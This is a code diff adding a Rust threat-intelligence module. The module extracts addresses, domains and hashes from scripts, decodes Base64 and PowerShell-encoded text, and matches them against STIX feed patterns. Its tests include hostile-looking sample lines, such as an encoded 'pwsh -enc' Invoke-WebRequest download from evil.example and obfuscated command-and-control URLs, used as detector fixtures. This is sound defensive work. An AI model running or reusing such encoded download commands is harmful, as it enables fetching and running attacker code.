@@ -1,0 +1,697 @@
+//! Threat intelligence: what a script could reach, and what a feed says is bad. Pure, so the rules
+//! can be tested without a network. A feed's text is untrusted input, like a script.
+use crate::intake::{Finding, Severity};
+use base64::{engine::general_purpose::STANDARD, Engine};
+use serde::{Deserialize, Serialize};
+use std::{
+    collections::BTreeMap,
+    net::{IpAddr, Ipv4Addr, Ipv6Addr},
+};
+
+/// A script that names more places than this is reported, not silently cut short.
+pub const MAX_OBSERVABLES: usize = 5000;
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord, Hash, Serialize, Deserialize)]
+#[serde(rename_all = "snake_case")]
+pub enum Kind {
+    Sha256,
+    Sha1,
+    Md5,
+    Domain,
+    Ip,
+    /// A block of addresses, such as 198.51.100.0/24. Only feeds have these.
+    Range,
+    Url,
+}
+impl Kind {
+    pub const EVERY: [Self; 7] = [
+        Self::Sha256,
+        Self::Sha1,
+        Self::Md5,
+        Self::Domain,
+        Self::Ip,
+        Self::Range,
+        Self::Url,
+    ];
+    pub fn as_str(self) -> &'static str {
+        match self {
+            Self::Sha256 => "sha256",
+            Self::Sha1 => "sha1",
+            Self::Md5 => "md5",
+            Self::Domain => "domain",
+            Self::Ip => "ip",
+            Self::Range => "range",
+            Self::Url => "url",
+        }
+    }
+    pub fn parse(name: &str) -> Option<Self> {
+        Self::EVERY.into_iter().find(|k| k.as_str() == name)
+    }
+    pub fn is_file(self) -> bool {
+        matches!(self, Self::Sha256 | Self::Sha1 | Self::Md5)
+    }
+}
+/// Something a script could reach, and the first line that mentions it.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct Observable {
+    pub kind: Kind,
+    pub value: String,
+    pub line: Option<u32>,
+}
+/// An indicator that matched something in a script.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+pub struct Match {
+    pub feed: String,
+    pub indicator: String,
+    /// What the feed calls it.
+    pub name: String,
+    pub kind: Kind,
+    /// What the feed lists.
+    pub listed: String,
+    /// What the script has. Different for a name under a listed domain, or an address in a range.
+    pub found: String,
+    pub line: Option<u32>,
+}
+/// What to do about a script that names a listed address. A listed file is always blocked.
+#[derive(Debug, Clone, Copy, Default, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(rename_all = "snake_case")]
+pub enum OnMatch {
+    #[default]
+    Block,
+    Review,
+}
+impl Match {
+    pub fn finding(&self, on_match: OnMatch) -> Finding {
+        let about = if self.name.is_empty() {
+            String::new()
+        } else {
+            format!(" as \u{201c}{}\u{201d}", self.name)
+        };
+        let (severity, detail) = if self.kind.is_file() {
+            (
+                Severity::High,
+                format!("This file is on the {} threat list{about}", self.feed),
+            )
+        } else {
+            // Only an exact match is certain enough to block. A name under a listed domain might
+            // belong to someone else.
+            let severity = match on_match {
+                OnMatch::Block if self.kind != Kind::Domain || self.listed == self.found => {
+                    Severity::High
+                }
+                _ => Severity::Medium,
+            };
+            let under = if self.listed == self.found {
+                String::new()
+            } else {
+                format!(" ({})", self.listed)
+            };
+            (
+                severity,
+                format!(
+                    "Mentions {}, which is on the {} threat list{under}{about}",
+                    self.found, self.feed
+                ),
+            )
+        };
+        Finding {
+            rule: "threat-list".into(),
+            severity,
+            detail: detail.chars().take(300).collect(),
+            line: self.line,
+        }
+    }
+}
+
+/// Puts a value in the one form both sides are compared in. `None` if it isn't what it claims.
+pub fn normalise(kind: Kind, value: &str) -> Option<String> {
+    let value = value.trim();
+    if value.is_empty() || value.len() > 2048 {
+        return None;
+    }
+    let hex = |length: usize| {
+        (value.len() == length && value.bytes().all(|b| b.is_ascii_hexdigit()))
+            .then(|| value.to_ascii_lowercase())
+    };
+    match kind {
+        Kind::Sha256 => hex(64),
+        Kind::Sha1 => hex(40),
+        Kind::Md5 => hex(32),
+        Kind::Domain => domain(value),
+        Kind::Ip => {
+            let (address, prefix) = value.split_once('/').unwrap_or((value, ""));
+            let address: IpAddr = address.parse().ok()?;
+            let whole = if address.is_ipv4() { "32" } else { "128" };
+            (prefix.is_empty() || prefix == whole)
+                .then_some(address)
+                .filter(public)
+                .map(|a| a.to_string())
+        }
+        Kind::Range => {
+            let (address, prefix) = value.split_once('/')?;
+            let address: IpAddr = address.parse().ok()?;
+            let prefix: u8 = prefix.parse().ok()?;
+            // Anything wider would match half the internet.
+            let (least, most) = if address.is_ipv4() {
+                (12, 31)
+            } else {
+                (32, 127)
+            };
+            ((least..=most).contains(&prefix) && public(&address))
+                .then(|| format!("{}/{prefix}", network(address, prefix)))
+        }
+        Kind::Url => url(value),
+    }
+}
+fn network(address: IpAddr, prefix: u8) -> IpAddr {
+    match address {
+        IpAddr::V4(a) => {
+            Ipv4Addr::from(u32::from(a) & (u32::MAX << (32 - u32::from(prefix)))).into()
+        }
+        IpAddr::V6(a) => {
+            Ipv6Addr::from(u128::from(a) & (u128::MAX << (128 - u32::from(prefix)))).into()
+        }
+    }
+}
+/// Whether an address is inside a listed range.
+pub fn within(range: &str, address: &str) -> bool {
+    let (Some((start, prefix)), Ok(address)) = (range.split_once('/'), address.parse::<IpAddr>())
+    else {
+        return false;
+    };
+    let (Ok(start), Ok(prefix)) = (start.parse::<IpAddr>(), prefix.parse::<u8>()) else {
+        return false;
+    };
+    let widest = if start.is_ipv4() { 32 } else { 128 };
+    start.is_ipv4() == address.is_ipv4()
+        && (1..=widest).contains(&prefix)
+        && network(address, prefix) == network(start, prefix)
+}
+/// Addresses that mean the same thing to everyone. A feed that lists a private one is a mistake.
+fn public(address: &IpAddr) -> bool {
+    match address {
+        IpAddr::V4(a) => {
+            let [first, second, ..] = a.octets();
+            !(a.is_private()
+                || a.is_loopback()
+                || a.is_link_local()
+                || a.is_broadcast()
+                || a.is_multicast()
+                || first == 0
+                || first >= 240
+                || first == 100 && (64..128).contains(&second))
+        }
+        IpAddr::V6(a) => {
+            let first = a.segments()[0];
+            !(a.is_loopback()
+                || a.is_unspecified()
+                || a.is_multicast()
+                || first & 0xfe00 == 0xfc00
+                || first & 0xffc0 == 0xfe80)
+        }
+    }
+}
+fn domain(value: &str) -> Option<String> {
+    let value = value.trim_end_matches('.').to_ascii_lowercase();
+    let labels: Vec<_> = value.split('.').collect();
+    let last = labels.last()?;
+    (labels.len() >= 2
+        && value.len() <= 253
+        && labels.iter().all(|l| {
+            (1..=63).contains(&l.len())
+                && !l.starts_with('-')
+                && !l.ends_with('-')
+                && l.bytes()
+                    .all(|b| b.is_ascii_alphanumeric() || b == b'-' || b == b'_')
+        })
+        && (2..=63).contains(&last.len())
+        && (last.bytes().all(|b| b.is_ascii_alphabetic()) || last.starts_with("xn--")))
+    .then_some(value)
+}
+fn url(value: &str) -> Option<String> {
+    let (scheme, rest) = value.split_once("://")?;
+    let scheme = scheme.to_ascii_lowercase();
+    if !matches!(scheme.as_str(), "http" | "https" | "ftp") {
+        return None;
+    }
+    let end = rest.find(['/', '?', '#']).unwrap_or(rest.len());
+    let (host, path) = rest.split_at(end);
+    let host = host.rsplit('@').next()?.to_ascii_lowercase();
+    let host = match (scheme.as_str(), host.rsplit_once(':')) {
+        ("http", Some((name, "80"))) | ("https", Some((name, "443"))) => name.to_string(),
+        _ => host,
+    };
+    let path = path.split('#').next().unwrap_or_default();
+    let path = if path == "/" { "" } else { path };
+    (!host.is_empty()).then(|| format!("{scheme}://{host}{path}"))
+}
+/// The domains above this one that a feed might list: "c2.evil.example" gives "evil.example".
+pub fn parents(domain: &str) -> impl Iterator<Item = &str> {
+    let dots = domain.matches('.').count();
+    domain
+        .match_indices('.')
+        .take(dots.saturating_sub(1))
+        .map(|(at, _)| &domain[at + 1..])
+}
+
+/// Everything in a script that a feed could list, each once. The second value is true if there were
+/// too many to keep.
+pub fn observables(text: &str) -> (Vec<Observable>, bool) {
+    let mut found: BTreeMap<(Kind, String), Option<u32>> = BTreeMap::new();
+    let mut too_many = false;
+    for (at, line) in text.lines().enumerate() {
+        let at = u32::try_from(at + 1).ok();
+        let mut keep = |kind, value: Option<String>| {
+            let Some(value) = value else { return };
+            if found.len() >= MAX_OBSERVABLES {
+                too_many |= !found.contains_key(&(kind, value));
+            } else {
+                found.entry((kind, value)).or_insert(at);
+            }
+        };
+        let mut crowded = search(&joined(line), &mut keep);
+        for hidden in decoded(line) {
+            for line in hidden.lines() {
+                crowded |= search(&joined(line), &mut keep);
+            }
+        }
+        too_many |= crowded;
+    }
+    let list = found
+        .into_iter()
+        .map(|((kind, value), line)| Observable { kind, value, line })
+        .collect();
+    (list, too_many)
+}
+/// Undoes the simplest ways to hide an address: 'ev'+'il.example', evil[.]example and hxxp://.
+fn joined(line: &str) -> String {
+    let mut out = String::with_capacity(line.len());
+    let mut rest = line;
+    while let Some(at) = rest.find(['\'', '"']) {
+        let quote = rest.as_bytes()[at];
+        let after = rest[at + 1..].trim_start();
+        let next = after
+            .strip_prefix('+')
+            .map(str::trim_start)
+            .filter(|n| n.as_bytes().first() == Some(&quote));
+        match next {
+            Some(next) => {
+                out.push_str(&rest[..at]);
+                rest = &next[1..];
+            }
+            None => {
+                out.push_str(&rest[..=at]);
+                rest = &rest[at + 1..];
+            }
+        }
+    }
+    out.push_str(rest);
+    out.replace("[.]", ".")
+        .replace("(.)", ".")
+        .replace("hxxp", "http")
+        .replace("hXXp", "http")
+}
+/// Text hidden as Base64, read both ways PowerShell writes it.
+fn decoded(line: &str) -> Vec<String> {
+    line.split(|c: char| !(c.is_ascii_alphanumeric() || matches!(c, '+' | '/' | '=')))
+        .filter(|word| word.len() >= 16)
+        .filter_map(|word| STANDARD.decode(word).ok())
+        .filter_map(|bytes| {
+            let wide = bytes.len() >= 4 && bytes.iter().skip(1).step_by(2).all(|b| *b == 0);
+            if wide {
+                let units: Vec<_> = bytes
+                    .as_chunks::<2>()
+                    .0
+                    .iter()
+                    .map(|b| u16::from_le_bytes(*b))
+                    .collect();
+                String::from_utf16(&units).ok()
+            } else {
+                String::from_utf8(bytes).ok()
+            }
+        })
+        .collect()
+}
+/// Returns true if the line has more web addresses than anyone would write.
+fn search(line: &str, keep: &mut impl FnMut(Kind, Option<String>)) -> bool {
+    let lower = line.to_ascii_lowercase();
+    let mut left = MAX_OBSERVABLES;
+    for scheme in ["http://", "https://", "ftp://"] {
+        for (at, _) in lower.match_indices(scheme) {
+            if left == 0 {
+                break;
+            }
+            left -= 1;
+            // Longer than any address we'd compare. Without a limit, a huge line of nothing but
+            // "http://" would be read again from every one of them.
+            let mut limit = line.len().min(at + 2100);
+            while !line.is_char_boundary(limit) {
+                limit -= 1;
+            }
+            let rest = &line[at..limit];
+            let end = rest
+                .find(|c: char| {
+                    c.is_whitespace() || c.is_control() || "\"'`<>(){}|\\^,;".contains(c)
+                })
+                .unwrap_or(rest.len());
+            keep(
+                Kind::Url,
+                normalise(Kind::Url, rest[..end].trim_end_matches('.')),
+            );
+        }
+    }
+    let word = |c: char| c.is_ascii_alphanumeric() || matches!(c, '.' | '-' | '_');
+    for token in line.split(|c| !word(c)) {
+        let token = token.trim_matches(|c| matches!(c, '.' | '-' | '_'));
+        if !token.contains('.') {
+            continue;
+        }
+        if token.parse::<Ipv4Addr>().is_ok() {
+            keep(Kind::Ip, normalise(Kind::Ip, token));
+        } else {
+            keep(Kind::Domain, normalise(Kind::Domain, token));
+        }
+    }
+    for token in line.split(|c: char| !(c.is_ascii_hexdigit() || c == ':')) {
+        if token.matches(':').count() >= 2 && token.len() >= 6 && token.parse::<Ipv6Addr>().is_ok()
+        {
+            keep(Kind::Ip, normalise(Kind::Ip, token));
+        }
+    }
+    left == 0
+}
+
+#[derive(Debug, Clone, PartialEq)]
+enum Token {
+    Word(String),
+    Text(String),
+    Mark(char),
+}
+fn tokens(pattern: &str) -> Option<Vec<Token>> {
+    let mut out = vec![];
+    let mut chars = pattern.chars().peekable();
+    while let Some(c) = chars.next() {
+        match c {
+            c if c.is_whitespace() => {}
+            '\'' => {
+                let mut text = String::new();
+                loop {
+                    match chars.next()? {
+                        '\\' => text.push(chars.next()?),
+                        '\'' => break,
+                        other => text.push(other),
+                    }
+                }
+                // file:hashes.'SHA-256' is one path, not a path and a value.
+                match out.last_mut() {
+                    Some(Token::Word(path)) if path.ends_with('.') => path.push_str(&text),
+                    _ => out.push(Token::Text(text)),
+                }
+            }
+            '[' | ']' | '(' | ')' | ',' | '=' | '!' | '<' | '>' => out.push(Token::Mark(c)),
+            c => {
+                let mut word = String::from(c);
+                while let Some(next) =
+                    chars.next_if(|n| !n.is_whitespace() && !"'[](),=!<>".contains(*n))
+                {
+                    word.push(next);
+                }
+                out.push(Token::Word(word));
+            }
+        }
+        if out.len() > 20_000 {
+            return None;
+        }
+    }
+    Some(out)
+}
+fn path_kind(path: &str) -> Option<Kind> {
+    let path = path.to_ascii_lowercase().replace(['"', '-'], "");
+    Some(match path.as_str() {
+        "file:hashes.sha256" => Kind::Sha256,
+        "file:hashes.sha1" => Kind::Sha1,
+        "file:hashes.md5" => Kind::Md5,
+        "domainname:value" => Kind::Domain,
+        "ipv4addr:value" | "ipv6addr:value" | "networktraffic:dst_ref.value" => Kind::Ip,
+        "url:value" => Kind::Url,
+        _ => return None,
+    })
+}
+/// What a STIX pattern says is bad on its own. "This address AND that port" isn't, so a pattern that
+/// needs several things to be true together gives nothing, instead of too much.
+pub fn pattern(pattern: &str) -> Vec<(Kind, String)> {
+    let Some(tokens) = tokens(pattern) else {
+        return vec![];
+    };
+    let mut out = vec![];
+    let mut at = 0;
+    while at < tokens.len() {
+        match &tokens[at] {
+            Token::Mark('[') => {
+                let Some(end) = tokens[at..].iter().position(|t| *t == Token::Mark(']')) else {
+                    return vec![];
+                };
+                out.extend(alternatives(&tokens[at + 1..at + end]));
+                at += end + 1;
+            }
+            Token::Word(word) if word.eq_ignore_ascii_case("or") => at += 1,
+            Token::Mark('(' | ')') => at += 1,
+            // AND, FOLLOWEDBY, WITHIN, REPEATS and START all need more than one sighting.
+            _ => return vec![],
+        }
+    }
+    out.sort();
+    out.dedup();
+    out
+}
+fn alternatives(tokens: &[Token]) -> Vec<(Kind, String)> {
+    let together = |t: &Token| {
+        matches!(t, Token::Word(w) if w.eq_ignore_ascii_case("and") || w.eq_ignore_ascii_case("not"))
+            || matches!(t, Token::Mark('!' | '<' | '>'))
+    };
+    if tokens.iter().any(together) {
+        return vec![];
+    }
+    let mut out = vec![];
+    for part in tokens.split(|t| matches!(t, Token::Word(w) if w.eq_ignore_ascii_case("or"))) {
+        let part: Vec<_> = part
+            .iter()
+            .filter(|t| !matches!(t, Token::Mark('(' | ')' | ',')))
+            .collect();
+        let (path, values) = match part.as_slice() {
+            [Token::Word(path), Token::Mark('='), Token::Text(value)] => (path, vec![value]),
+            [Token::Word(path), Token::Word(word), values @ ..]
+                if word.eq_ignore_ascii_case("in")
+                    && values.iter().all(|v| matches!(v, Token::Text(_))) =>
+            {
+                let values = values.iter().filter_map(|v| match v {
+                    Token::Text(v) => Some(v),
+                    _ => None,
+                });
+                (path, values.collect())
+            }
+            _ => continue,
+        };
+        let Some(kind) = path_kind(path) else {
+            continue;
+        };
+        for value in values {
+            let single = normalise(kind, value).map(|v| (kind, v));
+            let range = || {
+                (kind == Kind::Ip)
+                    .then(|| normalise(Kind::Range, value).map(|v| (Kind::Range, v)))
+                    .flatten()
+            };
+            out.extend(single.or_else(range));
+        }
+    }
+    out
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    fn found(text: &str) -> Vec<(Kind, String, u32)> {
+        observables(text)
+            .0
+            .into_iter()
+            .map(|o| (o.kind, o.value, o.line.unwrap()))
+            .collect()
+    }
+    fn has(text: &str, kind: Kind, value: &str) -> bool {
+        found(text).iter().any(|(k, v, _)| *k == kind && v == value)
+    }
+    #[test]
+    fn finds_places_a_script_could_reach_and_the_line() {
+        let text = "$u = 'https://C2.Evil.example:443/a/B?x=1'\n# nothing\nTest-Connection 203.0.113.9\nping 2001:db8::5";
+        let all = found(text);
+        assert!(all.contains(&(Kind::Url, "https://c2.evil.example/a/B?x=1".into(), 1)));
+        assert!(all.contains(&(Kind::Domain, "c2.evil.example".into(), 1)));
+        assert!(all.contains(&(Kind::Ip, "203.0.113.9".into(), 3)));
+        assert!(all.contains(&(Kind::Ip, "2001:db8::5".into(), 4)));
+    }
+    #[test]
+    fn sees_through_simple_hiding() {
+        assert!(has(
+            "$d = 'ev' + 'il.exam' + 'ple'",
+            Kind::Domain,
+            "evil.example"
+        ));
+        assert!(has(
+            "# hxxps://evil[.]example/x",
+            Kind::Url,
+            "https://evil.example/x"
+        ));
+        let plain = STANDARD.encode("iwr https://evil.example/a");
+        assert!(has(
+            &format!("$x = \"{plain}\""),
+            Kind::Domain,
+            "evil.example"
+        ));
+        let wide: Vec<u8> = "iwr https://evil.example/b"
+            .encode_utf16()
+            .flat_map(u16::to_le_bytes)
+            .collect();
+        let wide = STANDARD.encode(wide);
+        assert!(has(
+            &format!("pwsh -enc {wide}"),
+            Kind::Url,
+            "https://evil.example/b"
+        ));
+    }
+    #[test]
+    fn ignores_what_everyone_has() {
+        for text in [
+            "127.0.0.1",
+            "10.1.2.3",
+            "192.168.0.4",
+            "169.254.1.1",
+            "0.0.0.0",
+            "fe80::1",
+            "1.2.3",
+            "$a.b = 1.5",
+        ] {
+            assert!(!found(text).iter().any(|(k, ..)| *k == Kind::Ip), "{text}");
+        }
+    }
+    #[test]
+    fn says_when_there_are_too_many() {
+        let text: String = (0..MAX_OBSERVABLES + 5)
+            .map(|i| format!("h{i}.example\n"))
+            .collect();
+        let (all, too_many) = observables(&text);
+        assert_eq!(all.len(), MAX_OBSERVABLES);
+        assert!(too_many && !observables("a.example").1);
+    }
+    #[test]
+    fn a_hostile_line_is_still_quick() {
+        let start = std::time::Instant::now();
+        for text in ["http://", "'+'", "a.", "::", "\"", "QUFB"] {
+            observables(&text.repeat(4_000_000 / text.len()));
+        }
+        assert!(start.elapsed().as_secs() < 30, "{:?}", start.elapsed());
+    }
+    #[test]
+    fn odd_text_never_panics() {
+        for text in [
+            "é.example 'ü'+'x'",
+            "http://",
+            "https://@:/",
+            "'",
+            "\"+\"",
+            "::::::",
+            "http://é/ü'",
+            "[.]",
+            "\u{0}http://a\u{0}",
+        ] {
+            observables(text);
+            pattern(text);
+        }
+    }
+    #[test]
+    fn reads_the_patterns_feeds_really_use() {
+        let sha = "A".repeat(64);
+        let hash = format!(
+            "[file:hashes.'SHA-256' = '{sha}' OR file:hashes.MD5 = '{}']",
+            "b".repeat(32)
+        );
+        assert_eq!(
+            pattern(&hash),
+            [(Kind::Sha256, "a".repeat(64)), (Kind::Md5, "b".repeat(32))]
+        );
+        assert_eq!(
+            pattern("[domain-name:value = 'Evil.Example.']"),
+            [(Kind::Domain, "evil.example".into())]
+        );
+        assert_eq!(
+            pattern(
+                "[ipv4-addr:value = '198.51.100.7/32'] OR [url:value = 'http://Evil.example:80/']"
+            ),
+            [
+                (Kind::Ip, "198.51.100.7".into()),
+                (Kind::Url, "http://evil.example".into())
+            ]
+        );
+        assert_eq!(
+            pattern("[ipv4-addr:value IN ('198.51.100.9', '198.51.100.77/24')]"),
+            [
+                (Kind::Ip, "198.51.100.9".into()),
+                (Kind::Range, "198.51.100.0/24".into())
+            ]
+        );
+        // Another alternative we can't use doesn't spoil the one we can.
+        assert_eq!(
+            pattern("[file:name = 'x.exe' OR domain-name:value = 'evil.example']"),
+            [(Kind::Domain, "evil.example".into())]
+        );
+    }
+    #[test]
+    fn a_pattern_that_needs_more_than_one_thing_gives_nothing() {
+        for text in [
+            "[domain-name:value = 'evil.example' AND network-traffic:dst_port = 443]",
+            "[domain-name:value = 'a.example'] AND [ipv4-addr:value = '198.51.100.7']",
+            "[domain-name:value = 'a.example'] FOLLOWEDBY [domain-name:value = 'b.example']",
+            "[domain-name:value = 'a.example'] REPEATS 5 TIMES",
+            "[domain-name:value != 'good.example']",
+            "[NOT domain-name:value = 'good.example']",
+            "[domain-name:value LIKE '%.example']",
+            "[domain-name:value = 'a.example'",
+            "[ipv4-addr:value = '10.0.0.1']",
+            "[ipv4-addr:value = '0.0.0.0/0']",
+            "domain-name:value = 'a.example'",
+            "",
+        ] {
+            assert_eq!(pattern(text), [], "{text}");
+        }
+    }
+    #[test]
+    fn ranges_and_parent_domains() {
+        assert!(within("198.51.100.0/24", "198.51.100.200"));
+        assert!(!within("198.51.100.0/24", "198.51.101.1"));
+        assert!(!within("198.51.100.0/24", "2001:db8::1") && !within("nonsense", "1.1.1.1"));
+        assert!(within("2001:db8::/32", "2001:db8:1::9"));
+        let up: Vec<_> = parents("a.b.evil.example").collect();
+        assert_eq!(up, ["b.evil.example", "evil.example"]);
+        assert_eq!(parents("evil.example").count(), 0);
+    }
+    #[test]
+    fn a_match_says_who_lists_it_and_how_sure_we_are() {
+        let mut m = Match {
+            feed: "Example Feed".into(),
+            indicator: "indicator--1".into(),
+            name: "Loader C2".into(),
+            kind: Kind::Domain,
+            listed: "evil.example".into(),
+            found: "evil.example".into(),
+            line: Some(3),
+        };
+        let exact = m.finding(OnMatch::Block);
+        assert_eq!((exact.severity, exact.line), (Severity::High, Some(3)));
+        assert_eq!(exact.detail, "Mentions evil.example, which is on the Example Feed threat list as \u{201c}Loader C2\u{201d}");
+        assert_eq!(m.finding(OnMatch::Review).severity, Severity::Medium);
+        m.found = "cdn.evil.example".into();
+        assert_eq!(m.finding(OnMatch::Block).severity, Severity::Medium);
+        m.kind = Kind::Sha256;
+        assert_eq!(m.finding(OnMatch::Review).severity, Severity::High);
+    }
+}
